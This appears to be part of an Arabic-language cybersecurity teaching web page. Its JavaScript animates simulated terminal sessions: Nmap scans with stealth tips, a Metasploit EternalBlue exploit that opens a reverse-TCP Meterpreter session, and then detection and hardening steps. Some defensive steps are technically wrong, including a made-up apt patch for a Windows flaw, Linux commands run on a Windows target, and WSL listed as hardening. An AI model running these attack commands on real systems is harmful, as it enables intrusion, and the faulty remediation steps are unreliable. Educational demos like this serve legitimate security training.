+                {text: "╚═╝  ╚═╝╚══════╝  ╚═══╝  ╚═╝╚═╝  ╚═══╝╚═╝   ╚═╝      ╚═╝   ", type: "output", delay: 50},
+                {text: "", type: "output", delay: 100},
+                {text: "╔══════════════════════════════════════════════════════════╗", type: "output", delay: 50},
+                {text: "║       مختبر الحماية الشامل - الإصدار 2.1                ║", type: "output", delay: 50},
+                {text: "║      فهم الأدوات السيبرانية لبناء دفاعات أقوى         ║", type: "output", delay: 50},
+                {text: "╚══════════════════════════════════════════════════════════╝", type: "output", delay: 50},
+                {text: "", type: "output", delay: 100},
+                {text: "📁 النظام جاهز!", type: "success", delay: 100},
+                {text: "🔒 هذا النظام للأغراض التعليمية والتوعية الأمنية فقط", type: "warning", delay: 100},
+                {text: "", type: "output", delay: 100},
+                {text: "📋 التعليمات:", type: "info", delay: 100},
+                {text: "1. اختر أداة من الشريط الجانبي", type: "output", delay: 50},
+                {text: "2. اقرأ الشرح التفصيلي", type: "output", delay: 50},
+                {text: "3. جرب الأمثلة العملية", type: "output", delay: 50},
+                {text: "4. تعلم طرق الحماية", type: "output", delay: 50},
+                {text: "5. استخدم الأزرار التفاعلية", type: "output", delay: 50},
+                {text: "", type: "output", delay: 100},
+                {text: "root@security-lab:~# ", type: "prompt", delay: 200}
+            ];
+            
+            welcomeMessage.forEach((line, index) => {
+                setTimeout(() => {
+                    addTerminalLine(line.text, line.type);
+                }, line.delay);
+            });
+        }
+
+        function updateTerminalForTool(toolId) {
+            if (isTerminalAnimating) return;
+            isTerminalAnimating = true;
+            
+            const terminal = document.getElementById('terminalOutput');
+            terminal.innerHTML = '';
+            terminalLineIndex = 0;
+            
+            let demoContent = [];
+            
+            switch(toolId) {
+                case 'nmap':
+                    demoContent = [
+                        {text: "╔══════════════════════════════════════════════════════════╗", type: "output", delay: 50},
+                        {text: "║                    محاكاة هجوم Nmap                     ║", type: "output", delay: 50},
+                        {text: "╚══════════════════════════════════════════════════════════╝", type: "output", delay: 50},
+                        {text: "", type: "output", delay: 100},
+                        {text: "🎯 الهدف: 192.168.1.100", type: "info", delay: 100},
+                        {text: "👤 المهاجم: 192.168.1.50", type: "info", delay: 100},
+                        {text: "", type: "output", delay: 100},
+                        {text: "⚡ بدء الهجوم:", type: "warning", delay: 100},
+                        {text: "$ nmap -sS -T4 -A 192.168.1.100", type: "command", delay: 200},
+                        {text: "Starting Nmap 7.92 ( https://nmap.org )", type: "output", delay: 300},
+                        {text: "Nmap scan report for 192.168.1.100", type: "output", delay: 100},
+                        {text: "Host is up (0.045s latency).", type: "output", delay: 100},
+                        {text: "", type: "output", delay: 100},
+                        {text: "PORT     STATE    SERVICE      VERSION", type: "output", delay: 100},
+                        {text: "22/tcp   open     ssh          OpenSSH 8.2p1", type: "output", delay: 100},
+                        {text: "80/tcp   open     http         Apache httpd 2.4.41", type: "output", delay: 100},
+                        {text: "443/tcp  open     ssl/http     Apache httpd 2.4.41", type: "output", delay: 100},
+                        {text: "3389/tcp open     ms-wbt-server Microsoft Terminal Services", type: "output", delay: 100},
+                        {text: "445/tcp  open     microsoft-ds Samba smbd 4.6.2", type: "output", delay: 100},
+                        {text: "", type: "output", delay: 100},
+                        {text: "📊 معلومات إضافية:", type: "info", delay: 100},
+                        {text: "OS: Windows 10 Pro 2004", type: "output", delay: 100},
+                        {text: "Device type: general purpose", type: "output", delay: 100},
+                        {text: "Running: Microsoft Windows 10", type: "output", delay: 100},
+                        {text: "", type: "output", delay: 100},
+                        {text: "🛡️ بدء الدفاع:", type: "success", delay: 100},
+                        {text: "$ sudo iptables -A INPUT -p tcp --dport 3389 -j DROP", type: "command", delay: 200},
+                        {text: "✓ تم حجب منفذ RDP غير الآمن", type: "success", delay: 300},
+                        {text: "$ sudo iptables -A INPUT -p tcp --dport 445 -j REJECT", type: "command", delay: 200},
+                        {text: "✓ تم رفض منفذ SMB المعرض للثغرات", type: "success", delay: 300},
+                        {text: "$ sudo fail2ban-client set sshd banip 192.168.1.50", type: "command", delay: 200},
+                        {text: "✓ تم حظر IP المهاجم في Fail2ban", type: "success", delay: 300},
+                        {text: "", type: "output", delay: 100},
+                        {text: "📈 نتيجة الحماية:", type: "info", delay: 100},
+                        {text: "✅ منافذ RDP و SMB محمية", type: "success", delay: 100},
+                        {text: "✅ IP المهاجم محظور", type: "success", delay: 100},
+                        {text: "✅ نظام الاكتشاف يعمل", type: "success", delay: 100},
+                        {text: "", type: "output", delay: 100},
+                        {text: "💡 تلميح: استخدم -sS للمسح المتخفي و -T0 للتخفي التام", type: "info", delay: 100},
+                        {text: "", type: "output", delay: 100},
+                        {text: "root@security-lab:~# ", type: "prompt", delay: 500}
+                    ];
+                    break;
+                    
+                case 'metasploit':
+                    demoContent = [
+                        {text: "╔══════════════════════════════════════════════════════════╗", type: "output", delay: 50},
+                        {text: "║                محاكاة هجوم Metasploit                   ║", type: "output", delay: 50},
+                        {text: "╚══════════════════════════════════════════════════════════╝", type: "output", delay: 50},
+                        {text: "", type: "output", delay: 100},
+                        {text: "🎯 الهدف: Windows Server 2019 (192.168.1.100)", type: "info", delay: 100},
+                        {text: "👤 المهاجم: Kali Linux (192.168.1.50)", type: "info", delay: 100},
+                        {text: "🎯 الثغرة: EternalBlue (MS17-010)", type: "warning", delay: 100},
+                        {text: "", type: "output", delay: 100},
+                        {text: "🚀 بدء Metasploit:", type: "warning", delay: 100},
+                        {text: "msf6 > use exploit/windows/smb/ms17_010_eternalblue", type: "command", delay: 200},
+                        {text: "[*] Using configured payload windows/x64/meterpreter/reverse_tcp", type: "output", delay: 100},
+                        {text: "msf6 exploit(ms17_010_eternalblue) > set RHOSTS 192.168.1.100", type: "command", delay: 200},
+                        {text: "RHOSTS => 192.168.1.100", type: "output", delay: 100},
+                        {text: "msf6 exploit(ms17_010_eternalblue) > set LHOST 192.168.1.50", type: "command", delay: 200},
+                        {text: "LHOST => 192.168.1.50", type: "output", delay: 100},
+                        {text: "msf6 exploit(ms17_010_eternalblue) > set LPORT 4444", type: "command", delay: 200},
+                        {text: "LPORT => 4444", type: "output", delay: 100},
+                        {text: "", type: "output", delay: 100},
+                        {text: "💣 تنفيذ الاستغلال:", type: "danger", delay: 100},
+                        {text: "msf6 exploit(ms17_010_eternalblue) > exploit", type: "command", delay: 200},
+                        {text: "[*] Started reverse TCP handler on 192.168.1.50:4444", type: "output", delay: 300},
+                        {text: "[*] 192.168.1.100:445 - Connecting to target for exploitation.", type: "output", delay: 200},
+                        {text: "[+] 192.168.1.100:445 - Connection established for exploitation.", type: "success", delay: 200},
+                        {text: "[+] 192.168.1.100:445 - Target OS selected valid for OS indicated by SMB reply", type: "success", delay: 200},
+                        {text: "[*] 192.168.1.100:445 - CORE raw buffer dump (42 bytes)", type: "output", delay: 200},
+                        {text: "[*] 192.168.1.100:445 - Target arch selected valid for arch indicated by DCE/RPC reply", type: "output", delay: 200},
+                        {text: "[+] 192.168.1.100:445 - Target is vulnerable.", type: "success", delay: 200},
+                        {text: "[*] 192.168.1.100:445 - Sending stage (200262 bytes) to 192.168.1.100", type: "output", delay: 200},
+                        {text: "[*] Meterpreter session 1 opened (192.168.1.50:4444 -> 192.168.1.100:49675)", type: "success", delay: 200},
+                        {text: "", type: "output", delay: 100},
+                        {text: "🎭 دخول Meterpreter:", type: "info", delay: 100},
+                        {text: "meterpreter > sysinfo", type: "command", delay: 200},
+                        {text: "Computer        : WIN-SERVER2019", type: "output", delay: 100},
+                        {text: "OS              : Windows 2019 (10.0 Build 17763).", type: "output", delay: 100},
+                        {text: "Architecture    : x64", type: "output", delay: 100},
+                        {text: "System Language : en_US", type: "output", delay: 100},
+                        {text: "Domain          : WORKGROUP", type: "output", delay: 100},
+                        {text: "Logged On Users : 2", type: "output", delay: 100},
+                        {text: "Meterpreter     : x64/windows", type: "output", delay: 100},
+                        {text: "", type: "output", delay: 100},
+                        {text: "🚨 اكتشاف الهجوم:", type: "warning", delay: 100},
+                        {text: "[!] تم اكتشاف الهجوم بواسطة Snort IDS:", type: "error", delay: 200},
+                        {text: "10/05 14:30:15.123456  [**] [1:2024218:2] ET EXPLOIT Possible EternalBlue", type: "error", delay: 200},
+                        {text: "10/05 14:30:15.123457  [**] [1:1000002:1] Possible Meterpreter Connection", type: "error", delay: 200},
+                        {text: "", type: "output", delay: 100},
+                        {text: "🛡️ تنشيط الدفاعات:", type: "success", delay: 100},
+                        {text: "$ sudo iptables -A INPUT -s 192.168.1.50 -j DROP", type: "command", delay: 200},
+                        {text: "✓ تم حظر IP المهاجم في جدار الحماية", type: "success", delay: 300},
+                        {text: "$ sudo systemctl stop smbd", type: "command", delay: 200},
+                        {text: "✓ تم إيقاف خدمة SMB المعرضة", type: "success", delay: 300},
+                        {text: "$ sudo apt install ms17-010-patch", type: "command", delay: 200},
+                        {text: "✓ تم تثبيت التصحيح الأمني لـ EternalBlue", type: "success", delay: 300},
+                        {text: "", type: "output", delay: 100},
+                        {text: "📊 نتيجة الحماية:", type: "info", delay: 100},
+                        {text: "✅ اكتشاف الهجوم بنجاح", type: "success", delay: 100},
+                        {text: "✅ حظر المهاجم فوراً", type: "success", delay: 100},
+                        {text: "✅ إصلاح الثغرة", type: "success", delay: 100},
+                        {text: "✅ منع هجمات مماثلة", type: "success", delay: 100},
+                        {text: "", type: "output", delay: 100},
+                        {text: "💡 تلميح: قم بتحديث Windows بانتظام وإيقاف خدمات SMB غير الضرورية", type: "info", delay: 100},
+                        {text: "", type: "output", delay: 100},
+                        {text: "root@security-lab:~# ", type: "prompt", delay: 500}
+                    ];
+                    break;
+                    
+                default:
+                    demoContent = [
+                        {text: `⚙️ تم التبديل إلى: ${toolId}`, type: "info", delay: 100},
+                        {text: `📖 اختر ${toolId} من القائمة لرؤية شرح مفصل`, type: "output", delay: 100},
+                        {text: "🔍 يمكنك قراءة الشرح في القسم الرئيسي", type: "output", delay: 100},
+                        {text: "💻 جرب الأمثلة العملية", type: "output", delay: 100},
+                        {text: "🛡️ تعلم كيفية الحماية", type: "output", delay: 100},
+                        {text: "", type: "output", delay: 100},
+                        {text: "root@security-lab:~# ", type: "prompt", delay: 200}
+                    ];
+            }
+            
+            demoContent.forEach((line, index) => {
+                setTimeout(() => {
+                    addTerminalLine(line.text, line.type);
+                }, line.delay);
+            });
+            
+            setTimeout(() => {
+                isTerminalAnimating = false;
+            }, demoContent.length * 100 + 500);
+        }
+
+        function addTerminalLine(text, type) {
+            const terminal = document.getElementById('terminalOutput');
+            const line = document.createElement('div');
+            line.className = 'terminal-line';
+            line.style.setProperty('--line-index', terminalLineIndex);
+            
+            if (type === 'prompt') {
+                line.innerHTML = `<span class="terminal-prompt">${text}</span><span class="cursor"></span>`;
+            } else if (type === 'command') {
+                line.innerHTML = `<span class="terminal-command">${text}</span>`;
+            } else if (type === 'success') {
+                line.innerHTML = `<span class="terminal-success">${text}</span>`;
+            } else if (type === 'error') {
+                line.innerHTML = `<span class="terminal-error">${text}</span>`;
+            } else if (type === 'warning') {
+                line.innerHTML = `<span class="terminal-warning">${text}</span>`;
+            } else if (type === 'info') {
+                line.innerHTML = `<span class="terminal-info">${text}</span>`;
+            } else if (type === 'danger') {
+                line.innerHTML = `<span style="color: var(--danger); font-weight: bold;">${text}</span>`;
+            } else {
+                line.innerHTML = `<span class="terminal-output">${text}</span>`;
+            }
+            
+            terminal.appendChild(line);
+            terminal.scrollTop = terminal.scrollHeight;
+            terminalLineIndex++;
+            terminalHistory.push({text, type, timestamp: new Date()});
+        }
+
+        function clearTerminal() {
+            const terminal = document.getElementById('terminalOutput');
+            terminal.innerHTML = '';
+            terminalLineIndex = 0;
+            terminalHistory = [];
+            
+            setTimeout(() => {
+                addTerminalLine("🧹 تم مسح الطرفية", "info");
+                addTerminalLine("🚀 النظام جاهز للأوامر الجديدة", "success");
+                addTerminalLine("", "output");
+                addTerminalLine("root@security-lab:~# ", "prompt");
+            }, 100);
+        }
+
+        // ===== التجارب التفاعلية =====
+        function runExperiment(experimentType) {
+            if (isTerminalAnimating) return;
+            isTerminalAnimating = true;
+            
+            const terminal = document.getElementById('terminalOutput');
+            
+            switch(experimentType) {
+                case 'nmap-basic-scan':
+                    simulateNmapBasic();
+                    break;
+                case 'nmap-stealth-scan':
+                    simulateNmapStealth();
+                    break;
+                case 'detect-nmap-attack':
+                    simulateNmapDetection();
+                    break;
+                case 'block-nmap-attacker':
+                    simulateNmapBlock();
+                    break;
+                case 'honeypot-trap':
+                    simulateHoneypot();
+                    break;
+                case 'secure-server-complete':
+                    simulateServerSecure();
+                    break;
+                case 'msf-eternalblue':
+                    simulateEternalBlue();
+                    break;
+                case 'msf-meterpreter':
+                    simulateMeterpreter();
+                    break;
+                case 'detect-meterpreter':
+                    simulateMeterpreterDetection();
+                    break;
+                case 'block-reverse-shell':
+                    simulateReverseShellBlock();
+                    break;
+                case 'harden-windows':
+                    simulateWindowsHardening();
+                    break;
+                case 'incident-response':
+                    simulateIncidentResponse();
+                    break;
+                default:
+                    addTerminalLine("❌ تجربة غير معروفة", "error");
+                    addTerminalLine("root@security-lab:~# ", "prompt");
+                    isTerminalAnimating = false;
+            }
+        }
+
+        function simulateNmapBasic() {
+            addTerminalLine("🎯 بدء محاكاة مسح Nmap أساسي", "info");
+            addTerminalLine("$ nmap -sV -O 192.168.1.1", "command");
+            
+            setTimeout(() => {
+                addTerminalLine("Starting Nmap 7.92...", "output");
+                addTerminalLine("Nmap scan report for router.local (192.168.1.1)", "output");
+                addTerminalLine("Host is up (0.002s latency).", "output");
+                addTerminalLine("", "output");
+                addTerminalLine("PORT     STATE SERVICE    VERSION", "output");
+                addTerminalLine("22/tcp   open  ssh        OpenSSH 7.9", "output");
+                addTerminalLine("53/tcp   open  domain     dnsmasq 2.80", "output");
+                addTerminalLine("80/tcp   open  http       lighttpd 1.4.53", "output");
+                addTerminalLine("443/tcp  open  ssl/http   lighttpd 1.4.53", "output");
+                addTerminalLine("", "output");
+                addTerminalLine("Device type: WAP|broadband router", "output");
+                addTerminalLine("Running: Linux 3.X|4.X", "output");
+                addTerminalLine("OS CPE: cpe:/o:linux:linux_kernel:3 cpe:/o:linux:linux_kernel:4", "output");
+                addTerminalLine("OS details: Linux 3.2 - 4.9", "output");
+                addTerminalLine("", "output");
+                addTerminalLine("✅ اكتشاف: راوتر منزلي يعمل على Linux", "success");
+                addTerminalLine("⚠️ خطر: منفذ 22 مفتوح للـ SSH", "warning");
+                addTerminalLine("💡 توصية: تغيير منفذ SSH أو إغلاقه", "info");
+                addTerminalLine("", "output");
+                addTerminalLine("root@security-lab:~# ", "prompt");
+                isTerminalAnimating = false;
+            }, 1000);
+        }
+
+        function simulateEternalBlue() {
+            addTerminalLine("💣 محاكاة استغلال EternalBlue", "danger");
+            addTerminalLine("msf6 > use exploit/windows/smb/ms17_010_eternalblue", "command");
+            
+            setTimeout(() => {
+                addTerminalLine("[*] Using configured payload windows/x64/meterpreter/reverse_tcp", "output");
+                addTerminalLine("msf6 exploit(ms17_010_eternalblue) > set RHOSTS 192.168.1.100", "command");
+                addTerminalLine("RHOSTS => 192.168.1.100", "output");
+                addTerminalLine("msf6 exploit(ms17_010_eternalblue) > exploit", "command");
+                
+                setTimeout(() => {
+                    addTerminalLine("[*] Started reverse TCP handler...", "output");
+                    addTerminalLine("[*] 192.168.1.100:445 - Target OS: Windows 7 Professional 7601 Service Pack 1", "output");
+                    addTerminalLine("[+] 192.168.1.100:445 - Target is vulnerable.", "success");
+                    addTerminalLine("[*] 192.168.1.100:445 - Sending stage...", "output");
+                    addTerminalLine("[*] Meterpreter session 1 opened", "success");
+                    addTerminalLine("", "output");
+                    addTerminalLine("🚨 ثغرة EternalBlue خطيرة!", "error");
+                    addTerminalLine("💡 كيف تحمي نفسك:", "info");
+                    addTerminalLine("1. تثبيت تحديث MS17-010", "output");
+                    addTerminalLine("2. إيقاف خدمة SMBv1", "output");
+                    addTerminalLine("3. استخدام جدار حماية", "output");
+                    addTerminalLine("4. مراقبة منفذ 445", "output");
+                    addTerminalLine("", "output");
+                    addTerminalLine("root@security-lab:~# ", "prompt");
+                    isTerminalAnimating = false;
+                }, 1000);
+            }, 500);
+        }
+
+        function simulateMeterpreterDetection() {
+            addTerminalLine("🔍 محاكاة اكتشاف Meterpreter", "info");
+            addTerminalLine("$ ps aux | grep -i meterpreter", "command");
+            
+            setTimeout(() => {
+                addTerminalLine("root      1234  0.0  0.5  24567  5123 ?        S    14:30   0:00 ./metsrv", "error");
+                addTerminalLine("", "output");
+                addTerminalLine("$ netstat -tulpn | grep 4444", "command");
+                
+                setTimeout(() => {
+                    addTerminalLine("tcp6       0      0 :::4444                 :::*                    LISTEN      1234/metsrv", "error");
+                    addTerminalLine("", "output");
+                    addTerminalLine("🚨 اكتشاف: عملية Meterpreter نشطة!", "error");
+                    addTerminalLine("⚡ الإجراءات المطلوبة:", "warning");
+                    addTerminalLine("1. kill -9 1234", "command");
+                    addTerminalLine("2. iptables -A INPUT -p tcp --dport 4444 -j DROP", "command");
+                    addTerminalLine("3. فحص النظام بحثاً عن backdoors", "output");
+                    addTerminalLine("", "output");
+                    addTerminalLine("✅ تم تنفيذ الإجراءات", "success");
+                    addTerminalLine("", "output");
+                    addTerminalLine("root@security-lab:~# ", "prompt");
+                    isTerminalAnimating = false;
+                }, 800);
+            }, 500);
+        }
+
+        // ===== تهيئة الصفحة =====
+        window.addEventListener('load', () => {
+            console.log('✅ نظام الحماية الشامل جاهز للعمل!');
+            
+            // تهيئة الطرفية
+            initTerminal();
+            
+            // إضافة تأثيرات CSS إضافية
+            addCustomStyles();
+            
+            // تحديث الطرفية بشكل دوري
+            setInterval(() => {
+                if (!isTerminalAnimating && Math.random() > 0.8) {
+                    const tips = [
+                        "💡 تذكر: تحديث أنظمتك بانتظام",
+                        "🔒 استخدم كلمات مرور قوية وفريدة",
+                        "🛡️ فعّل جدار الحماية دائمًا",
+                        "📊 احتفظ بنسخ احتياطية دورية",
+                        "👀 راقب سجلات النظام بانتظام",
+                        "🎯 نفذ مبدأ الامتياز الأدنى",
+                        "🌐 تشفير الاتصالات مهم",
+                        "📱 تحديث التطبيقات ضروري"
+                    ];
+                    
+                    const tip = tips[Math.floor(Math.random() * tips.length)];
+                    addTerminalLine(tip, "info");
+                    addTerminalLine("root@security-lab:~# ", "prompt");
+                }
+            }, 30000);
+        });
+
+        function addCustomStyles() {
+            const style = document.createElement('style');
+            style.textContent = `
+                .tool-section {
+                    display: none;
+                    opacity: 0;
+                    transform: translateY(20px);
+                    transition: opacity 0.5s, transform 0.5s;
+                }
+                
+                .tool-section.active {
+                    display: block;
+                    opacity: 1;
+                    transform: translateY(0);
+                }
+                
+                .code-block {
+                    display: none;
+                }
+                
+                .code-block.active-tab {
+                    display: block;
+                    animation: fadeIn 0.5s;
+                }
+                
+                @keyframes fadeIn {
+                    from { opacity: 0; }
+                    to { opacity: 1; }
+                }
+                
+                .protection-card {
+                    transition: all 0.3s ease;
+                }
+                
+                .protection-card:hover {
+                    transform: translateY(-8px);
+                    box-shadow: 0 15px 35px rgba(0, 0, 0, 0.3);
+                }
+                
+                .interactive-btn {
+                    transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+                }
+                
+                .interactive-btn:active {
+                    transform: scale(0.95);
+                }
+                
+                .terminal-line {
+                    animation: typeIn 0.1s forwards;
+                    animation-delay: calc(var(--line-index) * 100ms);
+                }
+            `;
+            document.head.appendChild(style);
+        }
+
+        // ===== وظائف محاكاة إضافية =====
+        function simulateNmapStealth() {
+            addTerminalLine("🎭 محاكاة مسح Nmap متخفي", "info");
+            addTerminalLine("$ nmap -sS -T2 -f --data-length 50 192.168.1.1", "command");
+            
+            setTimeout(() => {
+                addTerminalLine("Starting Nmap 7.92...", "output");
+                addTerminalLine("Note: Host seems down. If it is really up...", "warning");
+                addTerminalLine("All 1000 scanned ports are filtered", "output");
+                addTerminalLine("", "output");
+                addTerminalLine("✅ المسح المتخفي يصعب اكتشافه", "success");
+                addTerminalLine("💡 للحماية: استخدم IDS مثل Snort", "info");
+                addTerminalLine("", "output");
+                addTerminalLine("root@security-lab:~# ", "prompt");
+                isTerminalAnimating = false;
+            }, 1000);
+        }
+
+        function simulateNmapDetection() {
+            addTerminalLine("👁️ محاكاة اكتشاف هجوم Nmap", "info");
+            addTerminalLine("$ tail -f /var/log/snort/alert", "command");
+            
+            setTimeout(() => {
+                addTerminalLine("10/05 14:30:01 [**] [1:1000001:1] NMAP TCP Scan [**]", "error");
+                addTerminalLine("10/05 14:30:02 [**] [1:1000002:1] NMAP ICMP Ping Sweep [**]", "error");
+                addTerminalLine("", "output");
+                addTerminalLine("🚨 اكتشاف: هجوم Nmap نشط من 192.168.1.50", "error");
+                addTerminalLine("⚡ تنشيط Fail2ban:", "warning");
+                addTerminalLine("$ sudo fail2ban-client set nmap banip 192.168.1.50", "command");
+                
+                setTimeout(() => {
+                    addTerminalLine("✓ تم حظر 192.168.1.50", "success");
+                    addTerminalLine("", "output");
+                    addTerminalLine("✅ نظام الاكتشاف يعمل بشكل صحيح", "success");
+                    addTerminalLine("", "output");
+                    addTerminalLine("root@security-lab:~# ", "prompt");
+                    isTerminalAnimating = false;
+                }, 800);
+            }, 500);
+        }
+
+        function simulateWindowsHardening() {
+            addTerminalLine("🛡️ محاكاة تأمين Windows", "info");
+            addTerminalLine("> Enable-WindowsOptionalFeature -Online -FeatureName Microsoft-Windows-Subsystem-Linux", "command");
+            
+            setTimeout(() => {
+                addTerminalLine("", "output");
+                addTerminalLine("🔧 خطوات تأمين Windows:", "info");
+                addTerminalLine("1. تفعيل Windows Defender:", "output");
+                addTerminalLine("> Set-MpPreference -DisableRealtimeMonitoring $false", "command");
+                addTerminalLine("", "output");
+                addTerminalLine("2. تفعيل جدار الحماية:", "output");
+                addTerminalLine("> Set-NetFirewallProfile -Enabled True", "command");
+                addTerminalLine("", "output");
+                addTerminalLine("3. تحديث النظام:", "output");
+                addTerminalLine("> Install-WindowsUpdate -AcceptAll -AutoReboot", "command");
+                addTerminalLine("", "output");
+                addTerminalLine("4. تعطيل SMBv1:", "output");
+                addTerminalLine("> Disable-WindowsOptionalFeature -Online -FeatureName SMB1Protocol", "command");
+                addTerminalLine("", "output");
+                addTerminalLine("✅ Windows مؤمن الآن", "success");
+                addTerminalLine("", "output");
+                addTerminalLine("root@security-lab:~# ", "prompt");
+                isTerminalAnimating = false;
+            }, 500);
+        }
+    </script>
+</body>
+</html>
